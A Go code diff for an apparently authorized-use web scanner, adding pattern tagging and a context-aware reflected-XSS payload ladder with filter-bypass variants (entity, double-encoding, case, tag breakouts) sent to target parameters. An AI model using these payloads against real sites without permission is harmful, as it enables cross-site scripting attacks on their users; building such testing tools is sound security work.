@@ -19,6 +19,7 @@ import (
 	"sort"
 	"strings"
 
+	"github.com/nullchalant/arah/internal/gf"
 	"github.com/nullchalant/arah/internal/httpx"
 	"github.com/nullchalant/arah/internal/model"
 	"github.com/nullchalant/arah/internal/ui"
@@ -61,6 +62,7 @@ type Input struct {
 	Seed           string   // full -u URL (path/query) treated as a seed endpoint
 	URLs           []string // GAU/waybackurls/katana-style URL list (absolute)
 	ParamWords     []string // parameter names to try on discovered paths; nil = off
+	GF             []string // GF-style rule names to restrict probing to; nil = tag only
 	XSSOnly        bool     // skip redirect probes; run the XSS pipeline only
 	PayloadLevel   string   // "", "off", "basic", "advanced" (opt-in control testing)
 	CustomPayloads []string // extra payloads; {{TOKEN}} is substituted
@@ -75,6 +77,7 @@ type Stats struct {
 	Mode       string               // redirect+XSS | XSS-only
 	Endpoints  int                  // parameterized endpoints harvested or discovered
 	Discovered int                  // endpoints created by parameter guessing
+	Tagged     int                  // endpoints carrying at least one GF tag
 	Probes     int                  // reflection requests sent
 	Skipped    int                  // state-changing parameters skipped
 	Map        []model.SurfaceEntry // per-parameter reflection map (surface.json)
@@ -85,7 +88,8 @@ type endpoint struct {
 	page   string // page it was harvested from
 	param  string
 	value  string
-	source string // harvested | guessed | imported
+	source string   // harvested | guessed | imported
+	tags   []string // GF-style pattern tags
 }
 
 // Run executes the harvested → canary → classify → prove pipeline.
@@ -96,8 +100,17 @@ func Run(c *httpx.Client, in Input) ([]model.Finding, Stats) {
 	token := newToken()
 	eps, discovered := harvest(c, in, u)
 	st := Stats{Endpoints: len(eps), Discovered: discovered}
+	for _, ep := range eps {
+		if len(ep.tags) > 0 {
+			st.Tagged++
+		}
+	}
 	if len(eps) == 0 {
-		u.Info("reflection: no parameterized endpoints discovered")
+		if len(in.GF) > 0 {
+			u.Info("reflection: no endpoints matched GF pattern(s) %s", strings.Join(in.GF, ","))
+		} else {
+			u.Info("reflection: no parameterized endpoints discovered")
+		}
 		return nil, st
 	}
 	mode := "redirect+XSS"
@@ -106,6 +119,11 @@ func Run(c *httpx.Client, in Input) ([]model.Finding, Stats) {
 	}
 	st.Mode = mode
 	u.Info("reflection: %d endpoint(s) · %d guessed · mode %s · canary %s", len(eps), discovered, mode, token)
+	if len(in.GF) > 0 {
+		u.Info("gf: restricted to %s · %d endpoint(s) matched", strings.Join(in.GF, ","), st.Tagged)
+	} else if st.Tagged > 0 {
+		u.Info("gf: %d endpoint(s) tagged with a bug-class pattern", st.Tagged)
+	}
 	if payloadsEnabled(in) {
 		u.Info("payloads: level %q · %d custom · max %d per endpoint (opt-in, authorized only)",
 			payloadLevel(in), len(in.CustomPayloads), maxPayloads(in))
@@ -183,6 +201,10 @@ func harvest(c *httpx.Client, in Input, u *ui.UI) ([]endpoint, int) {
 		if assetPath(uu.Path) {
 			return
 		}
+		tags := gf.MatchAny(uu.String(), in.GF)
+		if len(in.GF) > 0 && len(tags) == 0 {
+			return // -gf filter: only probe endpoints matching a requested rule
+		}
 		q := uu.Query()
 		if len(q) == 0 {
 			return
@@ -198,7 +220,7 @@ func harvest(c *httpx.Client, in Input, u *ui.UI) ([]endpoint, int) {
 				continue
 			}
 			seen[key] = true
-			eps = append(eps, endpoint{url: uu.String(), page: page, param: name, value: q.Get(name), source: source})
+			eps = append(eps, endpoint{url: uu.String(), page: page, param: name, value: q.Get(name), source: source, tags: tags})
 			if len(eps) >= maxParams {
 				return
 			}
@@ -367,7 +389,7 @@ func probe(c *httpx.Client, in Input, token string, ep endpoint, u *ui.UI) ([]mo
 		probes   int
 	)
 	base, ua := in.Base, in.UA
-	entry := model.SurfaceEntry{URL: ep.url, Param: ep.param, Source: ep.source}
+	entry := model.SurfaceEntry{URL: ep.url, Param: ep.param, Source: ep.source, GF: ep.tags}
 
 	// Stage 2a: redirect canaries (skipped in XSS-only mode).
 	if redirectish(ep.param) && !in.XSSOnly {
@@ -439,55 +461,105 @@ func probe(c *httpx.Client, in Input, token string, ep endpoint, u *ui.UI) ([]mo
 	entry.ContentType = resp.Header.Get("Content-Type")
 	entry.CSP = resp.Header.Get("Content-Security-Policy")
 	body := string(resp.Body)
-	i := strings.Index(body, proofPayload)
-	if i < 0 {
-		kind := "unknown"
+
+	var (
+		kind     string
+		ctx      string
+		rawProof bool
+	)
+	if i := strings.Index(body, proofPayload); i >= 0 {
+		kind = classify(resp.Body, i)
+		rawProof = true
+		entry.Context, entry.Encoding = kind, "raw"
+		entry.Proof = "inert proof survived verbatim (quotes, >, <b>)"
+	} else {
+		ctx = "unknown"
 		if j := strings.Index(body, token); j >= 0 {
-			kind = classify(resp.Body, j)
+			ctx = classify(resp.Body, j)
 		}
-		entry.Context, entry.Encoding = kind, "encoded"
-		entry.Proof = "canary reflected; inert proof was encoded or filtered"
+		entry.Context = ctx
+	}
+
+	// Comment/RCDATA: the proof can "survive" while remaining inert inside the
+	// container, so injection is only proven by closing it and planting a
+	// marker in normal HTML.
+	if kind == "comment" || kind == "rcdata" || (ctx == "comment" || ctx == "rcdata") {
+		container := kind
+		if container == "" {
+			container = ctx
+		}
+		entry.Context, entry.Encoding = container, "raw"
+		if ok, bresp, bkind, burl := breakoutProof(c, ep, token, container, &probes); ok {
+			kind, resp, reqURL = bkind, bresp, burl
+			entry.Status = resp.Status
+			entry.ContentType = resp.Header.Get("Content-Type")
+			entry.CSP = resp.Header.Get("Content-Security-Policy")
+			entry.Context, entry.Encoding = bkind, "raw"
+			entry.Proof = "inert breakout survived (" + container + " → " + bkind + ")"
+			rawProof = true
+		} else {
+			if payloadsEnabled(in) {
+				if f, label, ok, _ := runLadder(c, in, ep, container, token, true, &probes); ok {
+					entry.Encoding = "raw"
+					entry.Proof = "ladder payload survived a filter (" +
+						fingerprint(proofPayload, body, token) + "): " + label
+					entry.FindingID, entry.Severity = f.ID, f.Severity
+					return []model.Finding{f}, []model.SurfaceEntry{entry}, probes
+				}
+			}
+			if !rawProof {
+				entry.Encoding = "encoded"
+				entry.Proof = "canary reflected; inert proof was encoded or filtered (" +
+					fingerprint(proofPayload, body, token) + ")"
+				return nil, []model.SurfaceEntry{entry}, probes
+			}
+			kind = container
+		}
+	}
+
+	if !rawProof {
+		// Filtered/encoded context: a decoder-aware ladder payload can still
+		// prove a bypass (entity decode, double URL decode, case transforms).
+		// It only counts when the full token-bearing payload reaches the body
+		// in executable form, so escaping-only filters stay negative.
+		if payloadsEnabled(in) {
+			if f, label, ok, _ := runLadder(c, in, ep, ctx, token, true, &probes); ok {
+				entry.Encoding = "raw"
+				entry.Proof = "ladder payload survived a filter (" +
+					fingerprint(proofPayload, body, token) + "): " + label
+				entry.FindingID, entry.Severity = f.ID, f.Severity
+				return []model.Finding{f}, []model.SurfaceEntry{entry}, probes
+			}
+		}
+		entry.Encoding = "encoded"
+		entry.Proof = "canary reflected; inert proof was encoded or filtered (" +
+			fingerprint(proofPayload, body, token) + ")"
 		return nil, []model.SurfaceEntry{entry}, probes
 	}
-	kind := classify(resp.Body, i)
-	entry.Context, entry.Encoding = kind, "raw"
-	entry.Proof = "inert proof survived verbatim (quotes, >, <b>)"
 
+	sev := severityFor(resp)
 	switch kind {
 	case "text", "attribute", "unquoted":
-		sev := model.SevHigh
-		if entry.CSP != "" {
-			sev = model.SevMedium
-		}
-		f := xssFinding(base, reqURL, ua, ep.param, kind, resp, token, proofPayload, sev)
-
-		// Phase 2 (opt-in): context payload ladder, only on a confirmed context.
-		ladder := payloadLadder(kind, token, in)
-		if len(ladder) > 0 {
-			confirmed, cfgURL := "", ""
-			var cfgResp *httpx.Response
-			for _, p := range ladder {
-				u2 := withParam(ep.url, ep.param, p)
-				r2, perr := c.Get(u2)
-				probes++
-				if perr != nil || masked(c, r2) {
-					continue
-				}
-				if strings.Contains(string(r2.Body), p) {
-					confirmed, cfgURL, cfgResp = p, u2, r2
-					break
-				}
-			}
-			if confirmed != "" {
-				f = payloadFinding(base, cfgURL, ua, ep.param, kind, confirmed, cfgResp, sev, token)
-				entry.Proof = "context payload reflected verbatim: " + confirmed
-			} else {
-				f.Description += fmt.Sprintf(" %d context payload(s) were filtered/encoded; manual bypass still required.", len(ladder))
-			}
+		f := xssFinding(base, reqURL, ua, ep.param, kind, resp, token, entry.Proof, sev)
+		if lf, label, ok, tried := runLadder(c, in, ep, kind, token, false, &probes); ok {
+			f = lf
+			entry.Proof = "context payload reflected verbatim: " + label
+		} else if tried > 0 {
+			f.Description += fmt.Sprintf(" %d context payload(s) were filtered/encoded; manual bypass still required.", tried)
 		}
 		entry.FindingID, entry.Severity = f.ID, f.Severity
 		findings = append(findings, f)
 	case "script", "style":
+		f := manualFinding(base, reqURL, ua, ep.param, kind, resp, token)
+		if lf, label, ok, tried := runLadder(c, in, ep, kind, token, false, &probes); ok {
+			f = lf
+			entry.Proof = "script-context payload reflected: " + label
+		} else if tried > 0 {
+			f.Description += fmt.Sprintf(" %d script payload(s) were filtered/encoded; manual breakout still required.", tried)
+		}
+		entry.FindingID, entry.Severity = f.ID, f.Severity
+		findings = append(findings, f)
+	case "comment", "rcdata":
 		f := manualFinding(base, reqURL, ua, ep.param, kind, resp, token)
 		entry.FindingID, entry.Severity = f.ID, f.Severity
 		findings = append(findings, f)
@@ -596,10 +668,10 @@ func redirectFinding(base, reqURL, ua string, status int, loc, param string, cli
 	}
 }
 
-func xssFinding(base, reqURL, ua, param, kind string, resp *httpx.Response, token, payload string, sev model.Severity) model.Finding {
+func xssFinding(base, reqURL, ua, param, kind string, resp *httpx.Response, token, proofNote string, sev model.Severity) model.Finding {
 	evidence := fmt.Sprintf(
-		"Request: GET %s\nResponse: HTTP %d · %s\nReflection context: %s\nProof: inert payload survived verbatim (quotes, >, <b> tag)\nCSP: %s\n\n...%s...",
-		reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, cspOrNone(resp), windowAround(resp.Body, payload, 160),
+		"Request: GET %s\nResponse: HTTP %d · %s\nReflection context: %s\nProof: %s\nCSP: %s\n\n...%s...",
+		reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, proofNote, cspOrNone(resp), windowAround(resp.Body, token, 160),
 	)
 	return model.Finding{
 		ID:       "reflected-xss-" + slug(param),
@@ -659,58 +731,322 @@ func maxPayloads(in Input) int {
 	return m
 }
 
+// candidate is one ladder payload. value is what goes into the query; raw
+// means value is already percent-encoded and must be appended verbatim; enc
+// marks entity-encoded payloads whose success requires the decoded form.
+type candidate struct {
+	value string
+	raw   bool
+	label string
+	enc   bool
+}
+
+func plainCand(s string) candidate  { return candidate{value: s, label: s} }
+func entityCand(s string) candidate { return candidate{value: s, label: s, enc: true} }
+func rawCand(human string) candidate {
+	return candidate{value: doublePercent(human), raw: true, label: human}
+}
+
+// doublePercent encodes a value twice (labs that URL-decode input twice need
+// the payload pre-encoded twice).
+func doublePercent(s string) string {
+	one := strings.ReplaceAll(url.QueryEscape(s), "+", "%20")
+	return strings.ReplaceAll(url.QueryEscape(one), "+", "%20")
+}
+
 // payloadLadder returns the custom payloads plus the context-appropriate
-// built-ins, capped per endpoint. Custom entries may use {{TOKEN}}.
-func payloadLadder(kind, token string, in Input) []string {
+// built-ins, capped per endpoint. Custom entries may use {{TOKEN}}. When the
+// context was filtered (proof did not survive), bypass candidates are ordered
+// first so the default cap does not spend every attempt on plain tags.
+func payloadLadder(kind, token string, in Input, filtered bool) []candidate {
 	if !payloadsEnabled(in) {
 		return nil
 	}
-	var out []string
+	var out []candidate
 	for _, p := range in.CustomPayloads {
 		p = strings.TrimSpace(strings.ReplaceAll(p, "{{TOKEN}}", token))
-		if p != "" {
-			out = append(out, p)
+		if p == "" {
+			continue
 		}
+		c := plainCand(p)
+		if strings.Contains(p, "&lt;") || strings.Contains(p, "&#") {
+			c.enc = true
+		}
+		out = append(out, c)
 	}
 	if l := strings.ToLower(strings.TrimSpace(in.PayloadLevel)); l == "basic" || l == "advanced" {
+		if filtered && l == "advanced" {
+			out = append(out, bypassCandidates(kind, token)...)
+		}
 		out = append(out, contextPayloads(kind, token, l)...)
 	}
+	out = dedupeCandidates(out)
 	if m := maxPayloads(in); len(out) > m {
 		out = out[:m]
 	}
 	return out
 }
 
-func contextPayloads(kind, token, level string) []string {
+// bypassCandidates are the decoder/case/space bypasses worth trying first when
+// a filter changed the inert proof.
+func bypassCandidates(kind, token string) []candidate {
 	call := "alert('" + token + "')"
 	switch kind {
 	case "text":
-		p := []string{
-			`<svg onload=` + call + `>`,
-			`<img src=x onerror=` + call + `>`,
-			`<details open ontoggle=` + call + `>`,
+		return []candidate{
+			entityCand(`&lt;img src=x onerror=` + call + `&gt;`),
+			entityCand(`&#60;svg onload=` + call + `&#62;`),
+			rawCand(`<svg onload=` + call + `>`),
+			plainCand(`<sCript>` + call + `</sCript>`),
+			plainCand(`<svg onload=` + call + `//`),
+		}
+	case "attribute":
+		return []candidate{
+			entityCand(`&quot;><svg onload=` + call + `>`),
+			plainCand(`'><img src=x onerror=` + call + `>`),
+			plainCand(`" onmouseover=` + call + ` "`),
+		}
+	case "unquoted":
+		return []candidate{
+			plainCand(`/onmouseover=` + call),
+			plainCand(` autofocus onfocus=` + call + ` x=`),
+		}
+	case "comment":
+		return []candidate{
+			entityCand(`--&gt;<svg onload=` + call + `&gt;`),
+			rawCand(`--><svg onload=` + call + `>`),
+		}
+	case "rcdata":
+		return []candidate{entityCand(`&lt;/title&gt;&lt;svg onload=` + call + `&gt;`)}
+	case "script", "style":
+		return []candidate{
+			plainCand(`</script><svg onload=` + call + `>`),
+			plainCand(`';` + call + `;//`),
+			plainCand(`</style><svg onload=` + call + `>`),
+		}
+	}
+	return nil
+}
+
+func dedupeCandidates(in []candidate) []candidate {
+	seen := map[string]bool{}
+	out := in[:0]
+	for _, c := range in {
+		key := fmt.Sprintf("%s|%s|%t|%t", c.value, c.label, c.raw, c.enc)
+		if seen[key] {
+			continue
+		}
+		seen[key] = true
+		out = append(out, c)
+	}
+	return out
+}
+
+// contextPayloads is the lab-derived bypass matrix: basic payloads answer
+// "does a context payload survive?", advanced variants add case, entity,
+// double-encoding, and space/parenthesis bypasses from the PortSwigger XSS
+// cheat sheet and the HackXpert RXSS ladder.
+func contextPayloads(kind, token, level string) []candidate {
+	call := "alert('" + token + "')"
+	switch kind {
+	case "text":
+		p := []candidate{
+			plainCand(`<svg onload=` + call + `>`),
+			plainCand(`<img src=x onerror=` + call + `>`),
+			plainCand(`<details open ontoggle=` + call + `>`),
+			plainCand(`<iframe srcdoc="<script>` + call + `</script>">`),
 		}
 		if level == "advanced" {
-			p = append(p, `<svg/onload=`+call+`>`, `<body onload=`+call+`>`)
+			p = append(p,
+				plainCand(`<sCript>`+call+`</sCript>`),
+				plainCand(`<svg onload=`+call+`//`),
+				entityCand(`&lt;img src=x onerror=`+call+`&gt;`),
+				entityCand(`&#60;svg onload=`+call+`&#62;`),
+				rawCand(`<svg onload=`+call+`>`),
+				plainCand(`<body onscroll=`+call+`><br><input autofocus>`),
+			)
 		}
 		return p
 	case "attribute":
-		p := []string{
-			`" autofocus onfocus=` + call + ` x="`,
-			`' autofocus onfocus=` + call + ` x='`,
+		p := []candidate{
+			plainCand(`" autofocus onfocus=` + call + ` x="`),
+			plainCand(`' autofocus onfocus=` + call + ` x='`),
+			plainCand(`"><svg onload=` + call + `>`),
+			plainCand(`'><svg onload=` + call + `>`),
 		}
 		if level == "advanced" {
-			p = append(p, `"><svg onload=`+call+`>`, `'><svg onload=`+call+`>`)
+			p = append(p,
+				plainCand(`'><img src=x onerror=`+call+`>`),
+				plainCand(`" onmouseover=`+call+` "`),
+				entityCand(`&quot;><svg onload=`+call+`>`),
+			)
 		}
 		return p
 	case "unquoted":
-		p := []string{`onmouseover=` + call + ` autofocus`}
+		p := []candidate{plainCand(`onmouseover=` + call + ` autofocus`)}
 		if level == "advanced" {
-			p = append(p, ` autofocus onfocus=`+call+` x=`)
+			p = append(p,
+				plainCand(` autofocus onfocus=`+call+` x=`),
+				plainCand(`/onmouseover=`+call),
+			)
+		}
+		return p
+	case "comment":
+		p := []candidate{
+			plainCand(`--><svg onload=` + call + `>`),
+			plainCand(`--><img src=x onerror=` + call + `>`),
+		}
+		if level == "advanced" {
+			p = append(p,
+				entityCand(`--&gt;<svg onload=`+call+`&gt;`),
+				rawCand(`--><svg onload=`+call+`>`),
+				plainCand(`--><body onscroll=`+call+`>`),
+			)
+		}
+		return p
+	case "rcdata":
+		p := []candidate{
+			plainCand(`</title><svg onload=` + call + `>`),
+			plainCand(`</textarea><img src=x onerror=` + call + `>`),
+		}
+		if level == "advanced" {
+			p = append(p, entityCand(`&lt;/title&gt;&lt;svg onload=`+call+`&gt;`))
+		}
+		return p
+	case "script":
+		p := []candidate{
+			plainCand(`';` + call + `;//`),
+			plainCand(`";` + call + `;//`),
+			plainCand(`</script><svg onload=` + call + `>`),
+		}
+		if level == "advanced" {
+			p = append(p,
+				plainCand(`'+`+call+`+'`),
+				plainCand(`${`+call+`}`),
+				plainCand(`</script><img src=x onerror=`+call+`>`),
+			)
+		}
+		return p
+	case "style":
+		p := []candidate{plainCand(`</style><svg onload=` + call + `>`)}
+		if level == "advanced" {
+			p = append(p, plainCand(`</style><img src=x onerror=`+call+`>`))
 		}
 		return p
 	}
 	return nil
+}
+
+// runLadder sends each candidate once and reports the first whose value
+// survives (after server-side decoding) into the response body.
+func runLadder(c *httpx.Client, in Input, ep endpoint, kind, token string, filtered bool, probes *int) (model.Finding, string, bool, int) {
+	ladder := payloadLadder(kind, token, in, filtered)
+	if len(ladder) == 0 {
+		return model.Finding{}, "", false, 0
+	}
+	for _, cand := range ladder {
+		reqURL := candidateURL(ep, cand)
+		resp, err := c.Get(reqURL)
+		*probes++
+		if err != nil || masked(c, resp) {
+			continue
+		}
+		if survives(string(resp.Body), cand) {
+			f := payloadFinding(in.Base, reqURL, in.UA, ep.param, kind, cand.label, resp, severityFor(resp), token)
+			return f, cand.label, true, len(ladder)
+		}
+	}
+	return model.Finding{}, "", false, len(ladder)
+}
+
+func candidateURL(ep endpoint, cand candidate) string {
+	if cand.raw {
+		return withRawParam(ep.url, ep.param, cand.value)
+	}
+	return withParam(ep.url, ep.param, cand.value)
+}
+
+// survives reports whether the payload reached the browser in an executable
+// form, accounting for servers that HTML- or URL-decode the input.
+func survives(body string, cand candidate) bool {
+	if cand.enc {
+		return strings.Contains(body, html.UnescapeString(cand.label))
+	}
+	if strings.Contains(body, cand.label) {
+		return true
+	}
+	if !cand.raw {
+		if d := html.UnescapeString(cand.label); d != cand.label && strings.Contains(body, d) {
+			return true
+		}
+	}
+	return false
+}
+
+// breakoutProof closes a comment/RCDATA element with an inert tag and reports
+// whether the marker landed in normal HTML.
+func breakoutProof(c *httpx.Client, ep endpoint, token, ctx string, probes *int) (bool, *httpx.Response, string, string) {
+	marker := "arah" + token
+	var payloads []string
+	if ctx == "comment" {
+		payloads = []string{"--><b id=" + token + ">" + marker + "</b>"}
+	} else {
+		payloads = []string{
+			"</title><b id=" + token + ">" + marker + "</b>",
+			"</textarea><b id=" + token + ">" + marker + "</b>",
+		}
+	}
+	for _, p := range payloads {
+		reqURL := withParam(ep.url, ep.param, p)
+		resp, err := c.Get(reqURL)
+		*probes++
+		if err != nil || masked(c, resp) {
+			continue
+		}
+		j := strings.Index(string(resp.Body), marker)
+		if j < 0 {
+			continue
+		}
+		if k := classify(resp.Body, j); k == "text" || k == "attribute" || k == "unquoted" {
+			return true, resp, k, reqURL
+		}
+	}
+	return false, nil, "", ""
+}
+
+// fingerprint names the observed filter behaviour for the surface map.
+func fingerprint(sent, body, token string) string {
+	w := windowAround([]byte(body), token, 120)
+	if w == "" {
+		w = body
+	}
+	if strings.Contains(w, strings.ToUpper(token)) {
+		return "uppercase transform"
+	}
+	for _, ent := range []string{"&lt;", "&quot;", "&#39;", "&#x27;", "&amp;"} {
+		if strings.Contains(w, ent) {
+			return "html-encoded"
+		}
+	}
+	for _, pct := range []string{"%3C", "%3c", "%3E", "%3e", "%22", "%27"} {
+		if strings.Contains(w, pct) {
+			return "url-encoded"
+		}
+	}
+	if noGT := strings.ReplaceAll(sent, ">", ""); noGT != sent && strings.Contains(body, noGT) {
+		return "'>' stripped"
+	}
+	if noLT := strings.ReplaceAll(sent, "<", ""); noLT != sent && strings.Contains(body, noLT) {
+		return "'<' stripped"
+	}
+	return "filtered"
+}
+
+func severityFor(resp *httpx.Response) model.Severity {
+	if strings.TrimSpace(resp.Header.Get("Content-Security-Policy")) != "" {
+		return model.SevMedium
+	}
+	return model.SevHigh
 }
 
 func payloadFinding(base, reqURL, ua, param, kind, payload string, resp *httpx.Response, sev model.Severity, token string) model.Finding {
@@ -722,7 +1058,7 @@ func payloadFinding(base, reqURL, ua, param, kind, payload string, resp *httpx.R
 		Target:   base,
 		URL:      reqURL,
 		Evidence: fmt.Sprintf("Request: GET %s\nResponse: HTTP %d · %s\nContext: %s\nPayload: %s\nCSP: %s\n\n...%s...",
-			reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, payload, cspOrNone(resp), windowAround(resp.Body, payload, 160)),
+			reqURL, resp.Status, resp.Header.Get("Content-Type"), kind, payload, cspOrNone(resp), windowAround(resp.Body, token, 160)),
 		Repro: fmt.Sprintf("curl -sS -A '%s' '%s' | grep -F '%s'", ua, reqURL, token),
 		Description: "A context-specific payload survived server-side filtering and was reflected verbatim. " +
 			"Server-side reflection is confirmed; browser execution was not verified by ARAH — verify manually or with a " +
@@ -749,6 +1085,23 @@ func withParam(rawurl, name, value string) string {
 	q := u.Query()
 	q.Set(name, value)
 	u.RawQuery = q.Encode() // percent-encodes quotes/tags → shell-safe
+	return u.String()
+}
+
+// withRawParam sets name to an already percent-encoded value without re-encoding
+// it, keeping the other query parameters intact. Used by double-encoding payloads.
+func withRawParam(rawurl, name, rawValue string) string {
+	u, err := url.Parse(rawurl)
+	if err != nil {
+		return rawurl
+	}
+	q := u.Query()
+	q.Del(name)
+	enc := q.Encode()
+	if enc != "" {
+		enc += "&"
+	}
+	u.RawQuery = enc + url.QueryEscape(name) + "=" + rawValue
 	return u.String()
 }
 
